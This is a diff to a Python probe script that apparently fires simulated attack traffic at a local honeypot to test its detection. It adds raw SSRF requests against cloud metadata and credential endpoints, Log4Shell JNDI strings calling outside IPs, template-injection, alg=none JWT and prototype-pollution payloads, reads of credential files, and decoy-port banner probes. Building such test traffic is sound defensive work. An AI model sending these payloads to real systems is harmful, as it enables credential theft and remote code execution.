@@ -3,6 +3,7 @@
 from __future__ import annotations
 
 import argparse
+import os
 import socket
 import time
 
@@ -18,6 +19,28 @@ SCENARIOS: dict[str, list[bytes]] = {
         b"GET /wp-admin HTTP/1.1\r\nHost: localhost\r\nUser-Agent: wpscan/3.8\r\n\r\n",
         b"GET /phpmyadmin HTTP/1.1\r\nHost: localhost\r\nUser-Agent: Nikto/2.5.0\r\n\r\n",
         b"GET /admin/config HTTP/1.1\r\nHost: localhost\r\nUser-Agent: python-requests/2.31\r\n\r\n",
+        b"GET /.aws/credentials HTTP/1.1\r\nHost: localhost\r\nUser-Agent: nuclei/3.2\r\n\r\n",
+        b"GET /.htpasswd HTTP/1.1\r\nHost: localhost\r\nUser-Agent: gobuster/3.6\r\n\r\n",
+        b"GET /actuator/env HTTP/1.1\r\nHost: localhost\r\nUser-Agent: dirsearch/0.4\r\n\r\n",
+    ],
+    "ssrf": [
+        b"GET /proxy?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/ HTTP/1.1\r\nHost: localhost\r\nUser-Agent: nuclei/3.2\r\n\r\n",
+        b"GET /webhook?callback=http://metadata.google.internal/computeMetadata/v1/ HTTP/1.1\r\nHost: localhost\r\nUser-Agent: python-httpx/0.27\r\n\r\n",
+        b"GET /fetch?target=file:///etc/passwd HTTP/1.1\r\nHost: localhost\r\nUser-Agent: curl/8.5\r\n\r\n",
+        b"GET /render?dest=gopher://127.0.0.1:6379/_INFO HTTP/1.1\r\nHost: localhost\r\nUser-Agent: python-requests/2.31\r\n\r\n",
+        b"POST /api/webhook HTTP/1.1\r\nHost: localhost\r\nUser-Agent: ssrfmap/1.0\r\nContent-Type: application/x-www-form-urlencoded\r\nContent-Length: 39\r\n\r\nurl=http://127.0.0.1:8080/api/v1/users",
+    ],
+    "ssti": [
+        b"GET /render?tpl=%7B%7B7*7%7D%7D HTTP/1.1\r\nHost: localhost\r\nUser-Agent: tplmap/0.5\r\n\r\n",
+        b"GET /greet?name=%7B%7Bconfig.__class__.__init__.__globals__%7D%7D HTTP/1.1\r\nHost: localhost\r\nUser-Agent: python-requests/2.31\r\n\r\n",
+        b"GET /search?q=${jndi:ldap://198.51.100.55:1389/Exploit} HTTP/1.1\r\nHost: localhost\r\nUser-Agent: ${jndi:rmi://203.0.113.10:1099/a}\r\n\r\n",
+        b"GET /view?expr=%23%7BT(java.lang.Runtime).getRuntime()%7D HTTP/1.1\r\nHost: localhost\r\nUser-Agent: nuclei/3.2\r\n\r\n",
+    ],
+    "api_abuse": [
+        b"GET /api/v1/admin HTTP/1.1\r\nHost: localhost\r\nUser-Agent: ffuf/v2.1\r\nX-Original-URL: /admin/config\r\n\r\n",
+        b"GET /api/profile?jwt=eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJyb2xlIjoiYWRtaW4ifQ. HTTP/1.1\r\nHost: localhost\r\nUser-Agent: curl/8.5\r\n\r\n",
+        b"POST /graphql HTTP/1.1\r\nHost: localhost\r\nUser-Agent: python-requests/2.31\r\nContent-Type: application/json\r\nContent-Length: 42\r\n\r\n{\"query\":\"{__schema{types{name}}}\"}",
+        b"POST /api/users/update HTTP/1.1\r\nHost: localhost\r\nUser-Agent: dalfox/2.9\r\nContent-Type: application/json\r\nContent-Length: 44\r\n\r\n{\"__proto__\":{\"is_admin\":true},\"user\":\"op\"}",
     ],
     "sqli": [
         b"GET /search?q=1'+OR+1%3D1-- HTTP/1.1\r\nHost: localhost\r\nUser-Agent: sqlmap/1.8\r\nX-Forwarded-For: 198.51.100.42\r\n\r\n",
@@ -110,7 +133,9 @@ SCENARIOS: dict[str, list[bytes]] = {
 # Preserve combined "injection" alias cleanly
 SCENARIOS["injection"] = [*SCENARIOS["sqli"], *SCENARIOS["xss"]]
 
-DECOY_PORTS = (2121, 2222, 3307, 8081, 8443)
+DECOY_PORTS = tuple(
+    int(p.strip()) for p in os.getenv("DECOY_PORTS", "2121,2222,3307,8081,8443").split(",") if p.strip()
+)
 
 
 def send_raw(host: str, port: int, payload: bytes) -> tuple[int, str]:
@@ -173,7 +198,35 @@ def run_honeytoken_scenario(host: str, port: int, *, delay: float = 0.03) -> lis
     ).encode("ascii")
     st, _ = send_raw(host, port, follow_req)
     samples.append({"scenario": "honeytoken", "method": "GET", "target": "/.env (trap cookie)", "status": st})
+
+    for canary_path in (
+        "/.aws/credentials",
+        "/latest/meta-data/iam/security-credentials/honeygrid-decoy-role",
+    ):
+        req = f"GET {canary_path} HTTP/1.1\r\nHost: localhost\r\nUser-Agent: pacu-canary/1.0\r\n\r\n".encode("ascii")
+        st, _ = send_raw(host, port, req)
+        samples.append({"scenario": "honeytoken", "method": "GET", "target": canary_path, "status": st})
+        if delay > 0:
+            time.sleep(delay)
+
+    replay_req = (
+        b"POST /api/status?canary=AKIA_DECOY_HONEYGRID_0000 HTTP/1.1\r\n"
+        b"Host: localhost\r\nUser-Agent: curl/8.5\r\n"
+        b"Content-Type: application/x-www-form-urlencoded\r\nContent-Length: 39\r\n\r\n"
+        b"probe_id=HONEYTOKEN_DECOY_0000_DO_NOT_USE"
+    )
+    st, _ = send_raw(host, port, replay_req)
+    samples.append({"scenario": "honeytoken", "method": "POST", "target": "/api/status (canary replay)", "status": st})
     return samples
+
+
+_PORT_PROBES: dict[int, bytes] = {
+    2121: b"USER admin\r\n",
+    2222: b"SSH-2.0-libssh_0.10.4\r\n",
+    3307: b"\x0f\x00\x00\x01ping-decoy",
+    8081: b"CONNECT internal-db:5432 HTTP/1.1\r\nHost: internal-db:5432\r\n\r\n",
+    8443: b"\x16\x03\x01\x00\x12decoy-client-hello",
+}
 
 
 def sweep_decoy_ports(host: str, *, delay: float = 0.03) -> list[dict]:
@@ -182,12 +235,29 @@ def sweep_decoy_ports(host: str, *, delay: float = 0.03) -> list[dict]:
     results: list[dict] = []
     for port in DECOY_PORTS:
         connected = False
+        banner = ""
         try:
-            with socket.create_connection((host, port), timeout=1.5):
+            with socket.create_connection((host, port), timeout=1.5) as sock:
                 connected = True
+                sock.settimeout(0.6)
+                try:
+                    pre = sock.recv(256)
+                    if pre:
+                        banner = pre.decode("latin-1", errors="replace").strip()[:80]
+                except OSError:
+                    pass
+                probe = _PORT_PROBES.get(port, b"HELLO honeygrid-probe\r\n")
+                if probe:
+                    sock.sendall(probe)
+                    try:
+                        post = sock.recv(256)
+                        if post and not banner:
+                            banner = post.decode("latin-1", errors="replace").strip()[:80]
+                    except OSError:
+                        pass
         except OSError:
             connected = False
-        results.append({"port": port, "connected": connected})
+        results.append({"port": port, "connected": connected, "banner": banner})
         if delay > 0:
             time.sleep(delay)
     return results
@@ -209,7 +279,7 @@ def run_scenario(
 
     if scenario == "portscan":
         port_results = sweep_decoy_ports(host, delay=delay)
-    elif scenario == "honeytoken":
+    elif scenario in ("honeytoken", "canary"):
         sent = run_honeytoken_scenario(host, port, delay=delay)
     else:
         if scenario == "all":
@@ -217,6 +287,9 @@ def run_scenario(
                 "directory",
                 "sqli",
                 "xss",
+                "ssrf",
+                "ssti",
+                "api_abuse",
                 "traversal",
                 "command",
                 "bruteforce",
@@ -266,7 +339,7 @@ def main() -> None:
     parser.add_argument("--delay", type=float, default=0.025)
     parser.add_argument(
         "--scenario",
-        choices=["all", *SCENARIOS.keys(), "honeytoken", "portscan"],
+        choices=["all", *SCENARIOS.keys(), "honeytoken", "canary", "portscan"],
         default="all",
         help="Named probe scenario to execute against localhost only",
     )
@@ -276,8 +349,9 @@ def main() -> None:
     if args.list:
         for name, items in SCENARIOS.items():
             print(f"{name}: {len(items)} request(s)")
-        print("honeytoken: 4 request(s) (robots + fake API + wp-login + trap cookie reuse)")
-        print(f"portscan: {len(DECOY_PORTS)} decoy TCP ports {DECOY_PORTS}")
+        print("honeytoken: 7 request(s) (robots + fake API + wp-login + trap cookie + AWS/IMDS canary replay)")
+        print("canary: alias for honeytoken")
+        print(f"portscan: {len(DECOY_PORTS)} interactive decoy TCP services {DECOY_PORTS}")
         return
 
     summary = run_scenario(args.host, args.port, args.scenario, delay=args.delay)
